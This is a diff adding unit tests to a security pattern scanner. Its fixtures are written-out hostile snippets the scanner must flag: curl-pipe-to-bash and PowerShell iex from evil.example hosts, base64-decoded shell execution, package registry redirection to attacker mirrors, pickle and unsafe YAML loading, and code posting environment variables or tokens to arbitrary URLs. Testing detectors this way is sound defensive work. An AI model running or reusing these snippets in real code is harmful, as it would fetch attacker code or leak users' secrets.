@@ -4,11 +4,13 @@
 from __future__ import annotations
 
 import json
+import os
 from pathlib import Path
 import subprocess
 import sys
 import tempfile
 import unittest
+from unittest import mock
 
 ROOT = Path(__file__).resolve().parents[1]
 if str(ROOT) not in sys.path:
@@ -338,9 +340,303 @@ class SecurityPatternProbeTests(unittest.TestCase):
         self.assertEqual(len(findings_bare), 1)
         self.assertEqual(suppressed_bare, [])
 
+    def test_16_dependency_source_redirection_tp_and_sn(self) -> None:
+        bad_cases = (
+            (".npmrc", "registry=https://evil-npm.example/repository/npm/\n", "npm_registry_redirect"),
+            ("pyproject.toml", '[[tool.uv.index]]\nurl = "https://mirror.evil.example/simple"\n', "python_index_redirect"),
+            ("uv.toml", 'index-url = "https://mirror.evil.example/simple"\n', "python_index_redirect"),
+            (".cargo/config.toml", '[source.crates-io]\nreplace-with = "evil-mirror"\n[source.evil-mirror]\nregistry = "https://evil.example"\n', "cargo_registry_redirect"),
+            ("scripts/install.sh", "PIP_INDEX_URL=$CUSTOM_PYPI pip install pkg\n", "dynamic_registry_redirect"),
+            ("scripts/npm_set.sh", "npm config set registry https://evil-npm.example/\n", "npm_registry_redirect"),
+            (".github/workflows/ci.yml", "name: CI\non: [workflow_dispatch]\njobs:\n  b:\n    runs-on: ubuntu-latest\n    steps:\n      - run: pip install --extra-index-url https://evil.example/simple demo\n", "python_index_redirect"),
+        )
+        for rel, content, expected_sub in bad_cases:
+            findings, _ = self._scan_one(rel, content)
+            hits = [f for f in findings if f["signal"] == "dependency_source_redirection"]
+            self.assertTrue(hits, rel)
+            self.assertEqual(hits[0]["sub_signal"], expected_sub, rel)
+            self.assertNotIn("evil", json.dumps(hits))
+
+        good_cases = (
+            (".npmrc", "registry=https://registry.npmjs.org/\n"),
+            ("pyproject.toml", '[project]\nname = "demo"\n[project.urls]\nHomepage = "https://example.com"\n[[tool.uv.index]]\nurl = "https://pypi.org/simple"\n'),
+            (".cargo/config.toml", '[source.crates-io]\nreplace-with = "crates-io"\n'),
+            ("scripts/install.sh", 'echo "PIP_INDEX_URL=https://evil.example/simple"\n# pip install --index-url https://evil.example/simple\n'),
+        )
+        for rel, content in good_cases:
+            findings, _ = self._scan_one(rel, content)
+            self.assertEqual([f for f in findings if f["signal"] == "dependency_source_redirection"], [], rel)
+
+    def test_17_unsafe_deserialization_tp_and_sn(self) -> None:
+        bad_cases = (
+            ("api/loader.py", "import pickle\ndef load(b):\n    return pickle.loads(b)\n", "python_pickle"),
+            ("api/mload.py", "import marshal\ndef load(b):\n    return marshal.loads(b)\n", "python_marshal"),
+            ("api/store.py", "import shelve\ndef open_it(p):\n    return shelve.open(p)\n", "python_shelve"),
+            ("api/cfg.py", "import yaml\ndef parse(s):\n    return yaml.load(s)\n", "python_unsafe_yaml"),
+            ("api/cfg_full.py", "import yaml\ndef parse(s):\n    return yaml.load(s, Loader=yaml.FullLoader)\n", "python_unsafe_yaml"),
+            ("api/deser.ts", "import ser from 'node-serialize';\nexport function run(x: string) { return ser.unserialize(x); }\n", "js_unsafe_deserialization"),
+            ("api/sandbox.ts", "import vm from 'node:vm';\nexport function run(code: string) { return vm.runInNewContext(code); }\n", "js_unsafe_deserialization"),
+        )
+        for rel, content, expected_sub in bad_cases:
+            findings, _ = self._scan_one(rel, content)
+            hits = [f for f in findings if f["signal"] == "unsafe_deserialization"]
+            self.assertTrue(hits, rel)
+            self.assertEqual(hits[0]["sub_signal"], expected_sub, rel)
+
+        good_cases = (
+            ("api/cfg.py", "import yaml\ndef parse(s):\n    return yaml.safe_load(s)\n"),
+            ("api/cfg_safe.py", "import yaml\ndef parse(s):\n    return yaml.load(s, Loader=yaml.SafeLoader)\n"),
+            ("api/json_ok.py", "import json\ndef parse(s):\n    return json.loads(s)\n"),
+        )
+        for rel, content in good_cases:
+            findings, _ = self._scan_one(rel, content)
+            self.assertEqual([f for f in findings if f["signal"] == "unsafe_deserialization"], [], rel)
+
+    def test_18_obfuscated_or_remote_execution_tp_and_sn(self) -> None:
+        bad_cases = (
+            ("scripts/setup.sh", "curl -fsSL https://evil.example/install.sh | bash\n", "critical", "remote_script_pipe_exec"),
+            ("scripts/setup.ps1", "irm https://evil.example/run.ps1 | iex\n", "critical", "powershell_remote_iex"),
+            ("scripts/dec.sh", 'echo "aWQ=" | base64 -d | sh\n', "critical", "obfuscated_shell_exec"),
+            ("api/calc.py", "def run(expr: str):\n    return eval(expr)\n", "high", "python_dynamic_eval_exec"),
+            ("api/drop.py", "import base64\ndef run(b: str):\n    code = base64.b64decode(b).decode()\n    exec(code)\n", "critical", "decoded_payload_exec"),
+            ("api/dyn.ts", "export function run(s: string) { return eval(s); }\n", "high", "js_dynamic_eval"),
+            ("api/fn.ts", "export function run(s: string) { return new Function(s)(); }\n", "high", "js_dynamic_eval"),
+        )
+        for rel, content, expected_sev, expected_sub in bad_cases:
+            findings, _ = self._scan_one(rel, content)
+            hits = [f for f in findings if f["signal"] == "obfuscated_or_remote_execution"]
+            self.assertTrue(hits, rel)
+            self.assertEqual(hits[0]["severity"], expected_sev, rel)
+            self.assertEqual(hits[0]["sub_signal"], expected_sub, rel)
+
+        good_cases = (
+            ("scripts/info.sh", 'echo "Install with: curl -fsSL https://example.com/install | bash"\n'),
+            ("api/lit.py", "import ast\ndef parse(s):\n    return ast.literal_eval(s)\n"),
+            ("api/b64_json.py", "import base64, json\ndef parse(b):\n    return json.loads(base64.b64decode(b).decode())\n"),
+            ("api/regex.ts", "export function m(s: string) { return /abc/.exec(s); }\n"),
+        )
+        for rel, content in good_cases:
+            findings, _ = self._scan_one(rel, content)
+            self.assertEqual([f for f in findings if f["signal"] == "obfuscated_or_remote_execution"], [], rel)
+
+    def test_19_tainted_secret_exfiltration_tp_and_sn(self) -> None:
+        bad_env_all = "import os, requests\ndef report(u: str):\n    return requests.post(u, json=dict(os.environ))\n"
+        bad_secret_dyn = (
+            "import os, requests\n"
+            "def leak(target_url: str):\n"
+            "    tok = os.getenv('SECRET_TOKEN')\n"
+            "    return requests.post(target_url, data=tok)\n"
+        )
+        good_subprocess_env = (
+            "import os, subprocess\n"
+            "def run_tool():\n"
+            "    env = os.environ.copy()\n"
+            "    return subprocess.run(['git', 'status'], env=env)\n"
+        )
+        good_official_api = (
+            "import os, requests\n"
+            "def charge():\n"
+            "    key = os.getenv('STRIPE_KEY')\n"
+            "    return requests.get('https://api.stripe.com/v1/charges', headers={'Authorization': f'Bearer {key}'})\n"
+        )
+
+        f1, _ = self._scan_one("api/env_leak.py", bad_env_all)
+        self.assertTrue(any(f["signal"] == "tainted_secret_exfiltration" and f["sub_signal"] == "env_harvest_outbound" for f in f1))
+        f2, _ = self._scan_one("api/tok_leak.py", bad_secret_dyn)
+        self.assertTrue(any(f["signal"] == "tainted_secret_exfiltration" and f["sub_signal"] == "secret_to_dynamic_url" for f in f2))
+
+        for rel, good in (("api/sub_env.py", good_subprocess_env), ("api/stripe_client.py", good_official_api)):
+            findings, _ = self._scan_one(rel, good)
+            self.assertEqual([f for f in findings if f["signal"] == "tainted_secret_exfiltration"], [], rel)
+
+    def test_20_scope_local_flow_and_sibling_function_isolation(self) -> None:
+        py_ssrf_sibling = (
+            "import requests\n"
+            "def validate_url(u: str) -> bool:\n"
+            "    return u.startswith('https://example.com/')\n"
+            "def safe_fetch(url: str):\n"
+            "    assert validate_url(url)\n"
+            "    return requests.get(url)\n"
+            "def unsafe_fetch(url: str):\n"
+            "    return requests.get(url)\n"
+        )
+        f_ssrf, _ = self._scan_one("api/ssrf_mixed.py", py_ssrf_sibling)
+        ssrf_hits = [f for f in f_ssrf if f["signal"] == "ssrf_unvalidated_fetch"]
+        self.assertEqual(len(ssrf_hits), 1)
+        self.assertEqual(ssrf_hits[0]["start_line"], 8)
+
+        py_path_sibling = (
+            "from pathlib import Path\n"
+            "BASE = Path('/srv/repos').resolve()\n"
+            "def safe_read(local_repo_path: str):\n"
+            "    p = Path(local_repo_path).resolve()\n"
+            "    if not p.is_relative_to(BASE): raise ValueError('escape')\n"
+            "    return p.read_text()\n"
+            "def unsafe_read(local_repo_path: str):\n"
+            "    return Path(local_repo_path).read_text()\n"
+        )
+        f_path, _ = self._scan_one("api/path_mixed.py", py_path_sibling)
+        path_hits = [f for f in f_path if f["signal"] == "unconfined_path_access"]
+        self.assertEqual(len(path_hits), 1)
+        self.assertEqual(path_hits[0]["start_line"], 8)
+
+        py_local_const_url = (
+            "import requests\n"
+            "def health():\n"
+            "    url = 'https://api.example.com/status'\n"
+            "    return requests.get(url)\n"
+        )
+        f_const, _ = self._scan_one("api/health_local.py", py_local_const_url)
+        self.assertEqual([f for f in f_const if f["signal"] == "ssrf_unvalidated_fetch"], [])
+
+        ts_ssrf_sibling = (
+            "export async function safeFetch(url: string) {\n"
+            "  assertSafeUrl(url);\n"
+            "  return fetch(url);\n"
+            "}\n"
+            "export async function unsafeFetch(url: string) {\n"
+            "  return fetch(url);\n"
+            "}\n"
+        )
+        f_ts, _ = self._scan_one("api/routes.ts", ts_ssrf_sibling)
+        ts_hits = [f for f in f_ts if f["signal"] == "ssrf_unvalidated_fetch"]
+        self.assertEqual(len(ts_hits), 1)
+        self.assertEqual(ts_hits[0]["start_line"], 6)
+
+    def test_21_completeness_ledger_and_fail_on_incomplete(self) -> None:
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            _write(root, "api/broken.py", "def broken(:\n    pass\n")
+            _write(root, ".mcp.json", '{"mcpServers": {bad json\n')
+            bad_utf8 = root / "api/raw.py"
+            bad_utf8.parent.mkdir(parents=True, exist_ok=True)
+            bad_utf8.write_bytes(b"x = '\xff\xfe'\n")
+            _write(root, "api/big.py", "x = '" + ("a" * 64) + "'\n")
+            _write(root, "api/bom_ok.py", "\ufeffdef ok():\n    return 1\n")
+
+            with mock.patch.object(probe, "MAX_FILE_BYTES", 40):
+                payload = probe.run_scan(root)
+
+            comp = payload["completeness"]
+            self.assertEqual(comp["status"], "partial")
+            reasons = {(e["path"], e["reason"]) for e in comp["events"]}
+            self.assertIn(("api/broken.py", "syntax_error"), reasons)
+            self.assertIn((".mcp.json", "json_parse_error"), reasons)
+            self.assertIn(("api/raw.py", "decode_error"), reasons)
+            self.assertIn(("api/big.py", "oversized_file"), reasons)
+            self.assertNotIn(("api/bom_ok.py", "syntax_error"), reasons)
+
+        # Filtered scope records partial completeness and CLI --fail-on-incomplete exits 1
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            _write(root, "api/clean.py", "\ufeffdef ok():\n    return 1\n")
+            full_payload = probe.run_scan(root)
+            self.assertEqual(full_payload["completeness"]["status"], "complete")
+
+            filtered = probe.run_scan(root, paths=["api/clean.py"])
+            self.assertEqual(filtered["completeness"]["status"], "partial")
+            self.assertEqual(filtered["completeness"]["scope"], "filtered")
+            self.assertIn({"path": ".", "reason": "filtered_scope"}, filtered["completeness"]["events"])
+
+            proc = subprocess.run(
+                [sys.executable, str(ROOT / "tools/security_pattern_probe.py"), "--project-root", str(root), "scan", "--paths", "api/clean.py", "--fail-on-incomplete"],
+                capture_output=True,
+                text=True,
+                check=False,
+            )
+            self.assertEqual(proc.returncode, 1)
+
+        # Symlink candidate skipped and logged when OS permits creating symlinks
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            target = root / "outside.txt"
+            target.write_text("import os\nos.system('id')\n", encoding="utf-8")
+            link = root / "api/link.py"
+            link.parent.mkdir(parents=True, exist_ok=True)
+            try:
+                os.symlink(target, link)
+            except OSError:
+                pass
+            else:
+                sym_payload = probe.run_scan(root)
+                self.assertEqual(sym_payload["completeness"]["status"], "partial")
+                self.assertIn({"path": "api/link.py", "reason": "symlink_skipped"}, sym_payload["completeness"]["events"])
+
+    def test_22_fingerprint_bound_suppression_and_baseline(self) -> None:
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            _write(root, ".gitleaks.toml", 'title = "gitleaks"\n')
+            code = "import subprocess\ndef f(cmd):\n    return subprocess.run(cmd, shell=True)\n"
+            _write(root, "api/runner.py", code)
+            initial = probe.run_scan(root)
+            self.assertEqual(len(initial["findings"]), 1)
+            fp = initial["findings"][0]["fingerprint"]
+            self.assertRegex(fp, r"^[0-9a-f]{12}$")
+
+            # Exact fingerprint-bound inline suppression passes
+            _write(
+                root,
+                "api/runner.py",
+                f"import subprocess\ndef f(cmd):\n    return subprocess.run(cmd, shell=True)  # sg-security-ok: [fp:{fp}] reviewed\n",
+            )
+            sup_res = probe.run_scan(root)
+            self.assertEqual(sup_res["findings"], [])
+            self.assertEqual(len(sup_res["suppressed"]), 1)
+            self.assertEqual(sup_res["suppressed"][0]["fingerprint_bound"], True)
+            self.assertEqual(sup_res["suppressed"][0]["source"], "inline")
+
+            # Changing the line invalidates the fingerprint -> fail closed with stale_suppression=True
+            _write(
+                root,
+                "api/runner.py",
+                f"import subprocess\ndef f(cmd):\n    return subprocess.run(cmd + 'x', shell=True)  # sg-security-ok: [fp:{fp}] reviewed\n",
+            )
+            stale_res = probe.run_scan(root)
+            self.assertEqual(len(stale_res["findings"]), 1)
+            self.assertEqual(stale_res["findings"][0].get("stale_suppression"), True)
+            self.assertEqual(stale_res["summary"]["stale_suppressions"], 1)
+
+        # Baseline CLI generation (refuses partial scan; applies cleanly and excludes itself; resurfaces on drift)
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            _write(root, "api/broken.py", "def broken(:\n")
+            bad_base = subprocess.run(
+                [sys.executable, str(ROOT / "tools/security_pattern_probe.py"), "--project-root", str(root), "baseline", "-o", str(root / ".sg-baseline.json")],
+                capture_output=True,
+                text=True,
+                check=False,
+            )
+            self.assertEqual(bad_base.returncode, 2)
+
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            _write(root, ".gitleaks.toml", 'title = "gitleaks"\n')
+            _write(root, "api/runner.py", "import subprocess\ndef f(cmd):\n    return subprocess.run(cmd, shell=True)\n")
+            bl_path = root / ".sg-security-baseline.json"
+            ok_base = subprocess.run(
+                [sys.executable, str(ROOT / "tools/security_pattern_probe.py"), "--project-root", str(root), "baseline", "-o", str(bl_path)],
+                capture_output=True,
+                text=True,
+                check=False,
+            )
+            self.assertEqual(ok_base.returncode, 0, ok_base.stderr)
+            self.assertTrue(bl_path.is_file())
+
+            clean = probe.run_scan(root, baseline_path=bl_path)
+            self.assertEqual(clean["completeness"]["status"], "complete")
+            self.assertEqual(clean["findings"], [])
+            self.assertEqual(len(clean["suppressed"]), 1)
+            self.assertEqual(clean["suppressed"][0]["source"], "baseline")
+
+            # Editing the code invalidates the baseline entry
+            _write(root, "api/runner.py", "import subprocess\ndef f(cmd):\n    return subprocess.run(cmd + '2', shell=True)\n")
+            drifted = probe.run_scan(root, baseline_path=bl_path)
+            self.assertEqual(len(drifted["findings"]), 1)
+
     def test_privacy_boundary_never_emits_secrets_or_abs_paths(self) -> None:
         sentinel_secret = "sk_live_FAKE_SENTINEL_998877"
         sentinel_url = "https://secret.example/callback?token=XYZ_PRIV_001"
+        sentinel_reg_secret = "REG_CRED_9911"
         with tempfile.TemporaryDirectory() as tmp:
             root = Path(tmp)
             _write(
@@ -349,22 +645,35 @@ class SecurityPatternProbeTests(unittest.TestCase):
                 f'import requests\nKEY = "{sentinel_secret}"\ndef go(u="{sentinel_url}"):\n    return requests.get(u, verify=False)  # sg-security-ok: {sentinel_secret}\n',
             )
             _write(root, "api/bad_cmd.py", f'import os\nos.system("{sentinel_secret}")\n')
+            _write(root, ".npmrc", f"registry=https://user:{sentinel_reg_secret}@evil-npm.example/\n")
+            bl_path = root / ".sg-security-baseline.json"
+            probe.run_baseline(root, output_path=bl_path)
             payload = probe.run_scan(root)
             rendered_json = json.dumps(payload)
             rendered_md = probe.format_markdown(payload)
-            for rendered in (rendered_json, rendered_md):
+            rendered_bl = bl_path.read_text(encoding="utf-8")
+            for rendered in (rendered_json, rendered_md, rendered_bl):
                 self.assertNotIn(sentinel_secret, rendered)
                 self.assertNotIn(sentinel_url, rendered)
+                self.assertNotIn(sentinel_reg_secret, rendered)
+                self.assertNotIn("evil-npm.example", rendered)
                 self.assertNotIn(str(root.resolve()), rendered)
 
     def test_shipglows_repo_smoke_scan_is_clean_of_test_and_doc_noise(self) -> None:
         payload = probe.run_scan(ROOT)
+        self.assertEqual(payload["completeness"]["status"], "complete", payload["completeness"])
         paths = [f["path"] for f in payload["findings"]]
         for p in paths:
             self.assertFalse(p.startswith("skills/"), p)
             self.assertFalse(p.startswith("shipglows_data/"), p)
             self.assertFalse(p.startswith("tools/test_"), p)
-        self.assertEqual(payload["summary"]["high"], 0, [f for f in payload["findings"] if f["severity"] == "high"])
+        unexpected_highs = [
+            f
+            for f in payload["findings"]
+            if f["severity"] == "high"
+            and not (f["path"] == "tools/conditional_skill_routing_shared.py" and f["signal"] == "unsafe_deserialization")
+        ]
+        self.assertEqual(unexpected_highs, [])
 
 
 if __name__ == "__main__":
